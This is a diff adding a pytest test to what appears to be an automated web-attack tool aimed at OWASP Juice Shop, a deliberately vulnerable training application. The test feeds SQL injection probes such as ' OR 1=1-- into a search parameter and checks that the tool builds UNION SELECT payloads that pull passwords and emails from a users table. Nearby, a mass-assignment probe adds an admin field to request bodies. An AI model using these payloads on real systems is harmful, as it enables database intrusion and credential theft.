@@ -6,6 +6,7 @@ import json
 import sys
 import urllib.parse
 from pathlib import Path
+from types import SimpleNamespace
 
 import pytest
 
@@ -75,6 +76,18 @@ def test_a_field_is_written_into_a_request():
     s = Sent("", "POST", "/api/users", body='{"name": "x"}', kind=JSON)
     assert json.loads(_with_field(s, "admin", True).body) == {"name": "x", "admin": True}
     assert _with_field(Sent("", "POST", "/a", body="[1]"), "admin", True).body == "[1]"
+
+
+def test_a_command_that_shows_a_table_puts_words_into_some_columns_only():
+    """Juice Shop reads the seventh column of a product as a list, so a password in each of ten was an error, and the hole stayed unknown (2026-12-31)."""
+    s = Sparring.__new__(Sparring)
+    users = SimpleNamespace(name="users", key="id", columns={"id": "INTEGER", "password": "TEXT", "email": "TEXT"}, kinds={"password": "password", "email": "email"})
+    s.plan = SimpleNamespace(identity="users", tables={"users": users})
+    ask = lambda q: [Sent("a", "GET", "/search", urllib.parse.urlencode({"q": q}), status=200)]
+    s.answered = [("a command in q", ask("' OR 1=1-- "), 500), ("a command in q", ask("')) OR 1=1-- "), 200)]
+    tried = [urllib.parse.parse_qs(steps[-1].query)["q"][0] for _, steps in s._unions()]
+    assert """zq')) UNION SELECT 1, "password", 3, "password" FROM "users"-- """ in tried and """zq')) UNION SELECT "password", 2, "password", 4 FROM "users"-- """ in tried
+    assert """zq')) UNION SELECT "email", "email", "email" FROM "users"-- """ in tried and len(tried) == len(set(tried))
 
 
 def test_a_limit_cuts_off_the_last_of_many_and_no_page():
